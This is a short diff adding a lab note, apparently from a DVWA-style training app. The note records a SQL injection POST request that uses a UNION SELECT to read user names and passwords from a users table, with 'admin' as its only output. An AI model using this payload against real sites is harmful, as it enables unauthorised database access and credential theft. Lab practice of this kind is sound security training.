@@ -1,0 +1,7 @@
+# SQL injection: UNION query to read the users table
+# level=impossible  2026-12-20 04:01:52 +0500
+$ POST /vulnerabilities/sqli/  id=1' UNION SELECT user, password FROM users#
+
+admin
+
+# (GET variant, for builds where the form uses GET)
